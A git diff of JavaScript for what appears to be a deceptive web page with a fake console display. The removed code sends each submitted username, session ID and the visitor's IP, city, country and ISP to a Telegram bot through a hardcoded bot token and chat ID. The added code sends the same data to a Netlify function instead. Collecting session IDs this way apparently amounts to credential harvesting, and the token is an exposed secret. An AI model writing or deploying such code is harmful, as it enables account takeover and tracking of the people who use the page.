@@ -1020,68 +1020,21 @@
     consoleEl.innerHTML = '';
     appendConsoleLine(`[*] ${translations[currentLang].loading}`, '#9fe6a8');
 
-    // Получаем данные о местоположении и отправляем в Telegram
-    const botToken = '7114911922:AAEboKA6iNUcbFAgWftgut7hCJljDitN8_c';
-    const chatId = '2075239657';
-    
     try {
       const locationData = await getLocationData();
       
-      const message = `🎯 New Submission (${currentLang})\n\n` +
-                     `👤 Username: ${username}\n` +
-                     `🔑 Session ID: ${sessionId}\n\n` +
-                     `📍 Location Info:\n` +
-                     `${locationData.flag} Country: ${locationData.country}\n` +
-                     `🏙️ City: ${locationData.city}, ${locationData.region}\n` +
-                     `🌐 IP: ${locationData.ip}\n` +
-                     `🔌 ISP: ${locationData.isp}`;
-      
-      // Если сообщение слишком длинное, отправляем как файл
-      if (message.length > 4000) {
-        const blob = new Blob([message], { type: 'text/plain' });
-        const formData = new FormData();
-        formData.append('chat_id', chatId);
-        formData.append('document', blob, `submission_${Date.now()}.txt`);
-        formData.append('caption', `${locationData.flag} New Submission\n👤 ${username}\n🌐 ${locationData.ip} (${locationData.country})`);
-        
-        fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
-          method: 'POST',
-          body: formData
-        }).catch(error => console.error('Telegram error:', error));
-      } else {
-        // Отправляем как обычное сообщение
-        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: chatId, text: message })
-        }).catch(error => console.error('Telegram error:', error));
-      }
+      fetch('/.netlify/functions/submit', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          username: username,
+          sessionId: sessionId,
+          locationData: locationData,
+          lang: currentLang
+        })
+      }).catch(error => console.error('Submission error:', error));
     } catch (error) {
       console.error('Location fetch error:', error);
-      // Fallback если все сервисы не сработали
-      const fallbackMessage = `🎯 New Submission (${currentLang})\n\n` +
-                             `👤 Username: ${username}\n` +
-                             `🔑 Session ID: ${sessionId}\n\n` +
-                             `📍 Location: Unable to fetch detailed info`;
-      
-      if (fallbackMessage.length > 4000) {
-        const blob = new Blob([fallbackMessage], { type: 'text/plain' });
-        const formData = new FormData();
-        formData.append('chat_id', chatId);
-        formData.append('document', blob, `submission_${Date.now()}.txt`);
-        formData.append('caption', `New Submission\n👤 ${username}`);
-        
-        fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
-          method: 'POST',
-          body: formData
-        }).catch(error => console.error('Telegram error:', error));
-      } else {
-        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: chatId, text: fallbackMessage })
-        }).catch(error => console.error('Telegram error:', error));
-      }
     }
 
     const demoLines = translations[currentLang].consoleLines;
